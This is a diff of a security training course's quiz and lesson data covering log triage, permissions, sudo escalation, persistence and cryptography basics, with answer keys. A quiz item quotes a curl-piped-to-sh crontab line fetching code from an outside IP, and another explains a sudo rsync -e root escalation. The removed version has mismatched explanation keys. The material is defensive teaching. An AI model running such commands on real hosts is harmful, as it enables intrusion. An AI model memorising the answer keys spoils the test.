+              "a": 1,
+              "why": "SSH keys prove possession of a private key file (something you have), while passwords rely on a memorized secret (something you know).",
+              "d": {
+                "0": "An SSH private key is a cryptographic file you possess, not a short secret you type from memory.",
+                "2": "Biometrics are physical traits like fingerprints, not key files.",
+                "3": "Keys are far stronger against brute-force guessing and never cross the network like passwords."
+              }
+            }
+          ]
+        }
       ],
-      challenge: [
-        { q: "auth.log shows a burst of 'Failed password for root' from 198.51.100.24 ending at 23:41, then 'Accepted password for deploy' from the same IP at 00:07. What is the decisive follow-up check?", ctx: `May 12 23:41:31 db01 sshd[8812]: Failed password for root from 198.51.100.24 port 33062 ssh2\nMay 13 00:07:44 db01 sshd[8901]: Accepted password for deploy from 198.51.100.24 port 33901 ssh2`, o: ["Check /etc/crontab — the burst pattern matches a scheduled job", "Check what the deploy session did after 00:07:44 — commands, escalations, new keys", "Check disk space — repeated failures indicate a full auth.log partition", "Check resolv.conf — the source IP may be a stale DNS entry"], a: 1, why: "A stopped burst followed by a success from the same source means the question is no longer 'did they get in' but 'what did they do next'.", d: {"0":"Tempting because bursts correlate with cron patterns — but a burst of failed SSH passwords from one external address is attack behavior; /etc/crontab answers 'what runs here', not 'who is hitting us'.","2":"This is the state-change discipline: the question moved from 'did they get in' to 'what did they do next' — post-login commands, escalations, and new keys are the decisive follow-up.","3":"Tempting because full disks do cause log weirdness — but the burst pattern describes the ATTACKER's pacing, not the logger's health; nothing in the lines suggests disk pressure."} },
-        { q: "In the /srv/deploy listing, app.conf is -rw-r----- deploy:webteam and its parent directory is drwxr-x--- deploy:webteam. Can a user outside webteam read README inside that directory?", o: ["No — the directory's --- for others blocks traversal, even though README is world-readable", "Yes — README's r-- for others overrides the directory's group restriction", "Only if the kernel falls back to other bits after failing the group check", "Only when the read happens through deploy-helper's setuid path"], a: 0, why: "Directory execute is required to traverse into the file; without it, the file's own bits are unreachable — permission checks stack along the path.", d: {"1":"This is the path-stacking rule: directory execute is required to traverse, the directory grants others nothing, so the file's world-readable bits are unreachable — checks stack along every path component.","2":"Tempting because README's own triple grants r to others — but file bits are checked only AFTER the path is traversable; a file's permissions cannot override a directory that blocks passage.","3":"Tempting because 'fall back to other bits' describes how some systems feel — but the kernel's walk is deterministic per object: owner, group, others on the DIRECTORY first, then the same walk on the file. No fallback rescues an untraversable path."} },
-        { q: "A sudoers line grants '(root) NOPASSWD: /usr/bin/rsync' to svc_backup, whose shell is /usr/sbin/nologin. An attacker with that account's key wants root. What is the realistic path?", o: ["Log in interactively, then su to root using the NOPASSWD entry as the password", "Invoke sudo rsync with arguments that launch a shell — the entry authorizes any invocation of the binary", "Change the shell in /etc/passwd first, since nologin blocks sudo entirely", "Wait for backup.timer to run rsync and inherit its root context"], a: 1, why: "sudo matches the command path; rsync's -e option executes a program of the caller's choosing, turning any rsync grant into a root shell.", d: {"0":"Tempting because 'su with NOPASSWD as the password' stitches the lesson's words together — but su is a different binary with different policy, and NOPASSWD is a sudoers concept su never reads.","2":"This is the argument-pinning lesson: sudo matches the command path, and rsync's -e option executes a program of the caller's choosing — any rsync grant becomes a root shell.","3":"Tempting because nologin blocked the login — but nologin never blocks sudo: sudo spawns its own process and consults sudoers, never the account's shell. No passwd edit is needed."} },
-        { q: "systemctl list-timers shows backup.timer and apt-daily.timer; crontab -l shows a nightly curl piped to sh. On a host where both fire at 03:00, which source do you treat as attacker-controlled and why?", o: ["The timers — systemd units are written by anyone with file access", "The crontab entry — it executes code fetched from an external IP, unreviewed by packaging", "Neither — both are authenticated configuration with the same trust level", "Both equally — anything on a schedule is malicious until proven otherwise"], a: 1, why: "Packaged timers carry provenance and review; a user crontab pulling remote code nightly has neither, which is the difference that matters.", d: {"0":"Tempting because 'anyone with file access writes units' — but unit directories are root-controlled, and packaged timers carry provenance; the asymmetry with a user crontab pulling remote code is the point.","2":"This is the provenance test: the cron entry fetches and executes external code on a schedule with no packaging or review — the defining pattern of attacker persistence.","3":"Tempting because 'both are authenticated config' sounds even-handed — but equal trust is exactly what the evidence refutes: one side is packaged and versioned, the other fetched remote code nightly."} },
-        { q: "An admin proposes rotating logs nightly on db01 instead of shipping auth.log to the collector, to 'preserve evidence better.' What is wrong with that trade?", o: ["Rotation compresses logs, which destroys the timestamps auditors need", "Local rotation keeps every copy on the host — a rooted attacker can edit or truncate all of it", "Rotation breaks sudo's ability to write new entries to auth.log", "The collector cannot parse rotated files, so evidence would be lost twice"], a: 1, why: "Evidence value comes from being beyond the attacker's reach; rotation improves retention on the very host that was compromised.", d: {"0":"Tempting because compression does accompany rotation — but timestamps survive gzip fine; the evidentiary loss is elsewhere and structural.","2":"This is the reach argument: rotation improves retention on the very host that was compromised; evidence value comes from copies the attacker cannot edit, which local rotation never provides.","3":"Tempting because rotation feels like it might disrupt writers — but rsyslog reopens the file transparently; the real problem is custody of the copies, not the writing process."} },
-      ],
+      "challenge": [
+        {
+          "q": "auth.log shows many 'Failed password for root' lines from 198.51.100.24 at 23:41, then 'Accepted password for deploy' from the same IP at 00:07. What is your top follow-up check?",
+          "o": [
+            "Check /etc/crontab because failed logins always mean a cron bug",
+            "Investigate everything the deploy session did after 00:07:44 (commands, sudo use, new keys, persistence)",
+            "Check disk space because failed logins mean auth.log is full",
+            "Check /etc/resolv.conf for a stale DNS entry"
+          ],
+          "a": 1,
+          "why": "Once the scanning IP successfully logged in, the host is compromised. You must trace every action taken after 00:07:44.",
+          "d": {
+            "0": "Repeated failed SSH logins from an external IP are brute-force attacks, not a local cron error.",
+            "2": "auth.log clearly kept recording lines up through 00:07:44, so the disk is not blocking logs.",
+            "3": "DNS settings do not explain why an external IP successfully authenticated as deploy."
+          }
+        },
+        {
+          "q": "In /srv/deploy, README is world-readable (-rw-r--r--), but the parent folder /srv/deploy is drwxr-x--- (deploy:webteam). Can a user outside webteam read README?",
+          "o": [
+            "No: the folder has --- for others, so users outside webteam cannot enter /srv/deploy to reach README",
+            "Yes: README's r-- for others overrides the folder's permissions",
+            "Yes, if they type the full file path directly",
+            "Only if they run ls -l first"
+          ],
+          "a": 0,
+          "why": "Linux checks execute (x) permission on every folder along the path. Without x on /srv/deploy, others cannot reach any file inside it.",
+          "d": {
+            "1": "File permissions never override a blocked parent directory.",
+            "2": "Even with the exact full path, entering a folder still requires the x (execute) bit.",
+            "3": "Running ls -l is also blocked when you lack read and execute permissions on the folder."
+          }
+        },
+        {
+          "q": "svc_backup has shell /usr/sbin/nologin and sudoers rule '(root) NOPASSWD: /usr/bin/rsync'. How could an attacker with code execution as svc_backup get root?",
+          "o": [
+            "Log in via SSH and type NOPASSWD as the root password",
+            "Run 'sudo /usr/bin/rsync' with a shell-escape flag like -e to launch a root shell",
+            "Edit /etc/passwd first because nologin blocks sudo",
+            "Wait for backup.timer to hand them a root terminal"
+          ],
+          "a": 1,
+          "why": "Because no arguments are restricted in sudoers, rsync's -e flag lets the caller execute any command as root.",
+          "d": {
+            "0": "NOPASSWD is a sudoers keyword, not a password, and nologin blocks interactive SSH logins.",
+            "2": "nologin does not block sudo, and a non-root user cannot edit /etc/passwd anyway.",
+            "3": "System timers run in the background and do not hand interactive terminals to other users."
+          }
+        },
+        {
+          "q": "systemctl list-timers shows backup.timer and apt-daily.timer, while crontab -l shows '0 3 * * * curl -s http://203.0.113.201/p.sh | sh'. Which one is clearly attacker persistence?",
+          "o": [
+            "The systemd timers, because anyone can edit system timers",
+            "The crontab line, because it downloads and runs unverified code from a raw external IP",
+            "Neither: both are standard maintenance jobs",
+            "Both equally, because all scheduled jobs are suspicious"
+          ],
+          "a": 1,
+          "why": "Fetching a script from an external IP over HTTP and piping it to sh is a classic attacker persistence pattern.",
+          "d": {
+            "0": "System timers in /etc/systemd/system require root to edit and here represent normal maintenance.",
+            "2": "Piping curl from a raw external IP straight into sh is not standard maintenance.",
+            "3": "Scheduled jobs like backups and apt updates are normal; you judge them by what command they run."
+          }
+        },
+        {
+          "q": "An admin suggests rotating auth.log nightly on db01 instead of shipping logs to a central server. What is the security weakness?",
+          "o": [
+            "Log rotation deletes timestamps from the file",
+            "Every rotated copy still lives on db01, so an attacker with root can edit or wipe all of them",
+            "Log rotation stops sudo from logging commands",
+            "Central log servers cannot store more than 7 days of logs"
+          ],
+          "a": 1,
+          "why": "Local rotation helps manage disk space, not evidence integrity. Only off-host shipping protects logs from a root attacker.",
+          "d": {
+            "0": "Rotating and compressing logs preserves the original timestamps inside them.",
+            "2": "Standard logrotate signals rsyslog/journald cleanly so logging continues.",
+            "3": "Central collectors (SIEMs) are specifically built to retain logs for months or years."
+          }
+        }
+      ]
     },
     {
-      id: "crypto",
-      title: "Cryptography Basics",
-      code: "CRP",
-      skill: "Given a base64 string, a SHA-256 digest, and ciphertext of the same file, identify which is which and state what each protects against",
-      blurb: "Encoding, hashing, keys, certificates — and why each one is not the others.",
-      tags: "base64 encoding hashing sha256 aes encryption symmetric asymmetric rsa ed25519 key exchange diffie-hellman pki tls certificate x509 expiry",
-      subs: [
+      "id": "crypto",
+      "title": "Cryptography Basics",
+      "code": "CRP",
+      "skill": "Given a base64 string, a SHA-256 digest, and ciphertext of the same file, identify which is which and state what each protects against",
+      "blurb": "Encoding, hashing, keys, certificates: and why each one is not the others.",
+      "tags": "base64 encoding hashing sha256 aes encryption symmetric asymmetric rsa ed25519 key exchange diffie-hellman pki tls certificate x509 expiry",
+      "subs": [
         {
-          id: "kinds", title: "Encoding vs hashing vs encryption", mins: 10,
-          puzzle: {"q":"A config file contains this line, and a reviewer approved it:\nDB_PASSWORD=c2VjcmV0cGFzczE=   # encrypted, safe to commit\nThree days later the file leaked in a public paste, and the password worked. What did the comment get wrong about the string?","hint":"Decode the string with any tool, using no key at all. Which of the three operations produces output like that?","answer":"The string is base64-encoded, not encrypted: anyone reverses it with no secret, which is exactly what the leaked paste proved. The comment's error is treating reversibility-without-a-key as protection. This lesson forces one question per operation: who can reverse it, and with what?"},
-          analogy: {"model":"Encoding is a translation into another language, hashing is a person's fingerprint, and encryption is a locked box. Translation can be undone by anyone fluent; a fingerprint identifies but never reconstructs the person; the box opens only for the key holder.","breaks":"Fingerprints are approximate and biological; hash digests are exact and deterministic — the same input always yields the same 64 hex characters, which is precisely why verification works. And a locked box hides its contents even in transit, whereas an encoded string hides nothing anywhere: the box metaphor must not bleed back onto base64."},
-          practice: {"worked":"The artifact gives three outputs for the same file. Narrate the identification: (1) 'c2VjcmV0cGFzczE=' — ends with '=', plain alphanumeric charset, decodes to readable text: encoding, reversible by anyone. (2) 'd66086d3...e27e' — exactly 64 hex characters, no key involved anywhere, input unrecoverable: hashing, one-way. (3) The 'Salted__' binary — a header naming a salt, requires -pass to read: encryption, key-required. Signal to burn in: each output's SHAPE names its operation — padding and readability, fixed hex length, salted binary.","step2":"The team must let users verify a downloaded backup's integrity over an untrusted channel. Hashing is already chosen — deterministic, public, one-way. Complete only the final step: what must the publisher distribute ALONGSIDE the digest for verification to mean anything, and why is a digest hosted on the same server as the file worthless?","step2sol":"The digest must travel over a channel an attacker cannot alter — an HTTPS page, a signed release note — because whoever controls the server can replace file and digest together. Verification is only as trustworthy as the channel that carried the reference digest.","step3":"Half-done: you can classify the three operations and you know password storage needs more than a fast hash. Finish it: state the two properties a password-hashing scheme adds over bare SHA-256, name two schemes that provide them, and give the one-line reason the artifact's SHA-256 of 'secretpass1' would fall in minutes on a GPU.","step3sol":"It must add a per-user random salt (defeats precomputed rainbow tables) and key stretching (burns real time per guess). PBKDF2 and bcrypt or argon2 both provide them. Bare SHA-256 runs billions of guesses per second on a GPU, and 'secretpass1' is low-entropy — an offline attack finishes in minutes.","blank":"You inherit a config directory holding three mystery strings: a 24-character base64-style token, a 64-character hex string, and a 'Salted__' file. Write the identification procedure: the one-line command that confirms each type, what each can and cannot protect, and the style-guide rule you would add so the next 'encrypted password' comment never survives review."},
-          critique: {"brief":"A teammate stored the service account's credential 'properly' per the note below. One property of the chosen operation will surface in the next breach.","code":"# /srv/app/deploy.env\ndeploy_pass_hash=8d969eef6ecad3c29a3a629280e686cf0c3f5d5a86aff3ca12020c923adc6c92\n# note: \"we store the SHA-256 of the password - irreversible,\n# so this is safe to commit to the shared repo\"","fix":"The flaw: SHA-256 of a low-entropy password is irreversible in theory and trivially crackable in practice — that digest shape is exactly what GPU rigs and precomputed tables chew through, so the leaked hash becomes the password in seconds or minutes. The assumption that broke it: 'irreversible equals safe', ignoring that an attacker never needs to invert the hash — only to match guesses against it. Fix: never commit password verifiers anywhere; store them salted and stretched (argon2 or bcrypt) in a credential store, and rotate any hash that has already touched a shared repo."},
-          intro: `<p>Three operations get confused daily: <strong>encoding</strong> (base64) is reversible by anyone, <strong>hashing</strong> (SHA-256) is a one-way fingerprint for verification, and <strong>encryption</strong> (AES) is reversible only with a key. Watching all three applied to the same 11-byte file makes the differences impossible to unsee.</p>`,
-          explain: `<div class="explain"><h4>Three operations, one question each</h4><p>Ask of each operation: who can reverse it, and with what? Encoding (base64) is reversible by anyone — it changes representation for transport and adds no secrecy. Hashing (SHA-256) is a one-way fingerprint — deterministic, fixed-length, infeasible to invert — used to verify integrity and to store password verifiers. Encryption (AES) is reversible only with the key, and that gate is the secrecy. The daily mix-up is calling base64 encrypted: c2VjcmV0cGFzczE= decodes to secretpass1 with any tool and no secret at all.</p><h4>Hashing properties that matter</h4><ul><li>Determinism: the same input always yields the same digest — this is exactly how file and download verification work.</li><li>Avalanche: flipping one input bit changes roughly half the output bits, so similar files look nothing alike.</li><li>Collision resistance: finding two inputs with one digest must be infeasible. MD5 and SHA-1 are broken for collisions, which is why signatures demand SHA-256 or better.</li></ul><h4>Password storage: salts, rainbow tables, key stretching</h4><p>A bare password hash is attackable offline: attackers precompute digests for billions of candidate passwords into rainbow tables and simply look yours up. A per-user random salt defeats that — the same password hashes differently for every user, so precomputed tables must be rebuilt per salt. Fast hashes still fall to brute force, because a modern GPU computes billions of SHA-256 digests per second; key stretching deliberately burns time instead. PBKDF2, bcrypt, scrypt, and argon2 iterate thousands to millions of times with a tunable work factor. Never store passwords with a bare fast hash; use a salted, stretched password-hashing scheme.</p><h4>Pitfalls and exam traps</h4><ul><li>Hashing verifies integrity but provides no secrecy: a leaked digest of a weak password becomes the password after one offline attack.</li><li>Encoded is never a synonym for encrypted — the single most-tested line in this topic.</li><li>A digest mismatch proves the input changed; it reveals nothing about what it changed into.</li></ul></div>`,
-          simple: { title: "Who can reverse it", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="135" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">BASE64</text><rect x="265" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">SHA256</text><rect x="490" y="40" width="190" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="585" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">AES</text></svg>` },
-          artifact: {
-            caption: "the same 11-byte file, three operations",
-            type: "terminal",
-            body: `$ printf 'secretpass1' &gt; note.txt        # 11 bytes\n$ base64 note.txt\nc2VjcmV0cGFzczE=\n$ sha256sum note.txt\nd66086d3dad88379ae3aa038282b3978574132262d4b8505660ab78c2e2ae27e  note.txt\n$ openssl enc -aes-256-cbc -pbkdf2 -salt -in note.txt -out note.enc -pass pass:spring-meadow-7\n$ od -A x -t x1z note.enc | head -2\n000000 53 61 6c 74 65 64 5f 5f 7a df 9e 76 a0 63 0e d0  &gt;Salted__z..v.c..&lt;\n000010 7c de c5 d8 f9 7e c0 cc e1 72 be 9c b5 fd f6 84  <span class="err"># binary ciphertext — reversible only with the key</span>`,
-            notes: `<p><span class="an">Key</span>The base64 string decodes with no secret — it is transport formatting, not protection. The digest verifies the file later but cannot be run backwards to recover the input. Only <strong>note.enc</strong> is confidential, and only while the passphrase stays secret.</p>`,
+          "id": "kinds",
+          "title": "Encoding vs hashing vs encryption",
+          "mins": 10,
+          "puzzle": {
+            "q": "A developer committed this line to Git and a reviewer approved it:\nDB_PASSWORD=c2VjcmV0cGFzczE=   # encrypted, safe to commit\nThree days later, the database was breached. Why did that 'encrypted' string fail to protect the password?",
+            "hint": "Notice the '=' sign at the end of c2VjcmV0cGFzczE=. What common encoding pads strings with '='?",
+            "answer": "c2VjcmV0cGFzczE= is Base64 encoding, not encryption. Anyone who sees it can decode it back to 'secretpass1' in one second without any key or password."
           },
-          diagram: {
-            title: "Three operations, three reversibilities",
-            svg: `<svg viewBox="0 0 720 180" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="300" y="15" width="120" height="34" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="37" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">note.txt</text><line x1="320" y1="49" x2="120" y2="90" stroke="hsl(217 32% 30%)"/><line x1="360" y1="49" x2="360" y2="90" stroke="hsl(217 32% 30%)"/><line x1="400" y1="49" x2="600" y2="90" stroke="hsl(217 32% 30%)"/><rect x="30" y="90" width="180" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="120" y="112" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">base64</text><text x="120" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">anyone decodes</text><rect x="270" y="90" width="180" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="112" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">sha256</text><text x="360" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">no reverse path</text><rect x="510" y="90" width="180" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="600" y="112" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="12">aes-256-cbc</text><text x="600" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">key required</text></svg>`,
+          "analogy": {
+            "model": "Think of the three like this: encoding is translating text into Morse code (anyone with the chart can read it), hashing is taking a fingerprint (proves a match, but you cannot rebuild the person from it), and encryption is locking a note inside a safe (you need the key to open it).",
+            "breaks": "While you cannot reverse a hash mathematically, attackers can still guess weak passwords, hash their guesses, and compare them to a stolen hash. That is why password storage uses slow, salted hashes (like Argon2 or bcrypt), not plain SHA-256."
           },
-          recall: `base64 = reversible by anyone. sha256 = one-way fingerprint. AES ciphertext = reversible with the key only. 'Encoded' is never a synonym for 'encrypted'.`,
-          quiz: [
-            { q: "A teammate pastes the base64 string from the artifact into a ticket labeled 'encrypted password'. What is the actual risk?", o: ["None — base64 requires a decryption key that only the ticket system holds", "Anyone who reads the ticket can decode it — base64 is reversible without any secret", "Base64 corrupts passwords; the value must be hex-encoded before storage", "The digest should have been used to decrypt it before pasting"], a: 1, why: "c2VjcmV0cGFzczE= is plain 'secretpass1'; encoding changes the representation, never the secrecy.", d: {"0":"Tempting because a key feels like it must be involved somewhere — but base64 takes no key by design; the ticket system holds nothing. The reversal is one command away for anyone who reads the ticket.","2":"This assumes changing representation changes secrecy: hex and base64 are both encodings, and switching between them alters nothing about who can read the value. The fix is a different operation, not a different alphabet.","3":"Plausible if 'digest' sounds like a decryption artifact — but a hash verifies and never decrypts; it has no inverse path at all. The sentence mixes two of the three operations this lesson separates."} },
-            { q: "You re-run sha256sum on note.txt tomorrow and get a different digest than the artifact's. What does that prove, and what does it not?", o: ["The file changed; it does not reveal what the original contents were", "The file was encrypted; the digest decrypts to show the old contents", "The hash algorithm failed; switch to MD5 for stability", "Nothing — sha256 output is randomized on every run by design"], a: 0, why: "A digest is a deterministic fingerprint: a mismatch means different input, and the one-way property is exactly why the original stays unknown.", d: {"1":"Tempting because a changed digest suggests the tool misbehaved — but encryption is a different operation from the one you re-ran, and the changed output has exactly one cause: the input changed.","2":"This assumes algorithm choice drives stability; SHA-256 is deterministic by specification, so the same input must yield the same digest or no verification anywhere would work. MD5 would not stabilize a changed file either.","3":"Tempting because 'randomized' explains any surprise output — but determinism is the property being tested: run it twice on the same bytes and you must get identical output, or every checksum system ever built would fail."} },
-            { q: "Which pairing of the artifact's three outputs to their properties is correct?", o: ["base64 — one-way; sha256 — key-required; ciphertext — anyone reverses", "base64 — anyone reverses; sha256 — one-way; ciphertext — key-required", "base64 — key-required; sha256 — anyone reverses; ciphertext — one-way", "All three are one-way transforms that cannot be inverted by anyone"], a: 1, why: "Encoding is representation, hashing is a one-way fingerprint, and only encryption ties recovery to a secret.", d: {"0":"This rotates all three properties at once — test each cell against the artifact's output shape: padding and readability, fixed hex length, salted binary. One operation reverses with a key, one with nothing, one never.","2":"This pairing inverts two cells: base64 needs no key and ciphertext is reversible. Walk the artifact line by line and ask what each output requires to be undone.","3":"All-three-one-way is refuted by the artifact itself: the base64 line decodes in a single command. The three operations differ exactly in who can undo them — that difference is the entire lesson."} },
-            {"q":"During evidence handling, an analyst copies auth.log to /tmp/evidence and runs sha256sum on the copy, recording the digest in the ticket. Reusing the Linux logs lesson's preservation step with this lesson's vocabulary, what does that digest actually buy — and what does it not?","o":["It encrypts the evidence, so attackers cannot read the copy","It proves the copy still matches the analyzed original — integrity verification; it does not conceal the contents or prove who created it","It compresses the log so the copy fits on a single disk","It proves the analyst performed the collection — non-repudiation with no further measures needed"],"a":1,"why":"A digest is a one-way integrity fingerprint: recompute it later and a mismatch proves tampering or corruption since the hash was taken. It adds no secrecy — the log stays fully readable — and no signature: anyone could have hashed the file. Non-repudiation would require a signature keyed to the analyst, a different mechanism from a bare hash.","d":{"0":"Tempting because both operations produce opaque-looking output — but hashing conceals nothing: the digest is public and the log remains readable. Secrecy is encryption's job; verification is the hash's.","2":"Tempting because 64 bytes is small — but digests are fixed-length regardless of input; no compression occurs. The property at work is determinism, not size.","3":"Tempting because the analyst DID run the command — but anyone can run sha256sum, so the digest alone binds the file to nothing. Non-repudiation requires a signature with the analyst's private key, which is a different operation from a bare hash."}},
-          ],
+          "practice": {
+            "worked": "Look at the artifact's three outputs for 'secretpass1'. Step 1: 'c2VjcmV0cGFzczE=' -> Base64 encoding (anyone can run base64 -d and read it). Step 2: 'd66086d3...ae27e' -> SHA-256 hash (one-way 64-hex-character fingerprint). Step 3: 'note.enc' -> AES ciphertext (reversible only with the secret key).",
+            "step2": "You run sha256sum on note.txt tomorrow and get a completely different hash than today's. What does that prove, and what does it NOT tell you?",
+            "step2sol": "It proves the file's bytes changed (integrity broke). It does NOT tell you what the original text was or which exact character changed.",
+            "step3": "An analyst copies auth.log to /tmp/evidence and records its sha256sum. Does hashing hide sensitive usernames in auth.log, or what is its actual purpose?",
+            "step3sol": "It does not hide anything in auth.log. The hash proves later that the evidence copy was not altered after collection (integrity).",
+            "blank": "Write a one-sentence rule to tell Encoding, Hashing, and Encryption apart by asking one question: 'Who can reverse it?'"
+          },
+          "critique": {
+            "brief": "A developer stored a deployment password as a plain SHA-256 hash in a config file. Spot the flaw.",
+            "code": "# /srv/app/deploy.env\ndeploy_pass_hash=8d969eef6ecad3c29a3a629280e686cf0c3f5d5a86aff3ca12020c923adc6c92\n# note: \"we store the SHA-256 of the password, so it is uncrackable\"",
+            "fix": "Plain, unsalted SHA-256 is fast to brute-force and vulnerable to lookup tables. In fact, 8d969eef... is the well-known SHA-256 hash of '123456' and cracks in milliseconds! Fix: use a strong password and store it with a slow, salted password hash like Argon2id or bcrypt (or use an SSH key / secrets manager)."
+          },
+          "intro": "<p>People constantly mix up three very different tools: <strong>Encoding</strong> (changing format so systems can read it, zero secrecy), <strong>Hashing</strong> (a one-way fingerprint to check integrity), and <strong>Encryption</strong> (locking data with a key so only key-holders can read it). Using encoding where you need encryption is one of the most common beginner mistakes.</p>",
+          "explain": "<div class=\"explain\"><h4>Three operations, three completely different goals</h4><ul><li><strong>Encoding</strong> (Base64, URL encoding, Hex): turns data into a safe transport format. <strong>Reversible by anyone with no key.</strong> Provides zero confidentiality.</li><li><strong>Hashing</strong> (SHA-256, SHA-512): turns any file or string into a fixed-length fingerprint (digest). <strong>One-way</strong>: you cannot turn the hash back into the original file, and changing even 1 bit completely changes the hash. Great for checking file integrity.</li><li><strong>Encryption</strong> (AES, ChaCha20, RSA): scrambles data using a secret key so only someone with the right key can turn it back into plaintext. Provides <strong>confidentiality</strong>.</li></ul><h4>Why plain SHA-256 is bad for passwords</h4><p>SHA-256 is designed to be super fast (great for hashing gigabyte files). That speed hurts passwords: an attacker with a GPU can test billions of password guesses per second against unsalted SHA-256 hashes. Always use a slow, salted password hashing algorithm like <strong>Argon2id</strong> or <strong>bcrypt</strong>.</p><h4>Common traps</h4><ul><li>Never treat Base64 as security. It is just formatting.</li><li>A hash proves integrity (whether a file changed), not secrecy.</li></ul></div>",
+          "simple": {
+            "title": "Who can reverse it",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"135\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">BASE64</text><rect x=\"265\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">SHA256</text><rect x=\"490\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"585\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">AES</text></svg>"
+          },
+          "artifact": {
+            "caption": "the same 11-byte file, three operations",
+            "type": "terminal",
+            "body": "$ printf 'secretpass1' &gt; note.txt        # 11 bytes\n$ base64 note.txt\nc2VjcmV0cGFzczE=\n$ sha256sum note.txt\nd66086d3dad88379ae3aa038282b3978574132262d4b8505660ab78c2e2ae27e  note.txt\n$ openssl enc -aes-256-cbc -pbkdf2 -salt -in note.txt -out note.enc -pass pass:spring-meadow-7\n$ od -A x -t x1z note.enc | head -2\n000000 53 61 6c 74 65 64 5f 5f 7a df 9e 76 a0 63 0e d0  &gt;Salted__z..v.c..&lt;\n000010 7c de c5 d8 f9 7e c0 cc e1 72 be 9c b5 fd f6 84  <span class=\"err\"># binary ciphertext: reversible only with the key</span>",
+            "notes": "<p><span class=\"an\">Key</span>The base64 string decodes with no secret: it is transport formatting, not protection. The digest verifies the file later but cannot be run backwards to recover the input. Only <strong>note.enc</strong> is confidential, and only while the passphrase stays secret.</p>"
+          },
+          "diagram": {
+            "title": "Three operations, three reversibilities",
+            "svg": "<svg viewBox=\"0 0 720 180\" role=\"img\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"300\" y=\"15\" width=\"120\" height=\"34\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"37\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">note.txt</text><line x1=\"320\" y1=\"49\" x2=\"120\" y2=\"90\" stroke=\"hsl(217 32% 30%)\"/><line x1=\"360\" y1=\"49\" x2=\"360\" y2=\"90\" stroke=\"hsl(217 32% 30%)\"/><line x1=\"400\" y1=\"49\" x2=\"600\" y2=\"90\" stroke=\"hsl(217 32% 30%)\"/><rect x=\"30\" y=\"90\" width=\"180\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"120\" y=\"112\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">base64</text><text x=\"120\" y=\"132\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">anyone decodes</text><rect x=\"270\" y=\"90\" width=\"180\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"112\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">sha256</text><text x=\"360\" y=\"132\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">no reverse path</text><rect x=\"510\" y=\"90\" width=\"180\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"600\" y=\"112\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"12\">aes-256-cbc</text><text x=\"600\" y=\"132\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">key required</text></svg>"
+          },
+          "recall": "Encoding = anyone reverses (no secret). Hashing = one-way fingerprint (integrity). Encryption = key required to reverse (confidentiality).",
+          "quiz": [
+            {
+              "q": "A teammate pastes 'c2VjcmV0cGFzczE=' into a ticket labeled 'encrypted password'. What is the real risk?",
+              "o": [
+                "The encryption key is too short to be secure",
+                "Anyone who sees the ticket can decode it immediately because Base64 needs no secret key",
+                "The string is a one-way hash and cannot be used to log in",
+                "Base64 can only be decoded on Linux machines"
+              ],
+              "a": 1,
+              "why": "Base64 is encoding, not encryption. Anyone can reverse it in one second with zero secret knowledge.",
+              "d": {
+                "0": "Base64 does not use a key at all.",
+                "2": "Base64 is completely reversible, unlike a one-way hash.",
+                "3": "Base64 is a universal standard built into every OS and browser."
+              }
+            },
+            {
+              "q": "You run sha256sum on note.txt tomorrow and get a different hash than today's. What does that prove?",
+              "o": [
+                "The file changed, though the hash does not reveal what the original contents were",
+                "Someone encrypted the file with AES-256",
+                "You can reverse the old hash to recover the original file",
+                "The file was only renamed, not modified"
+              ],
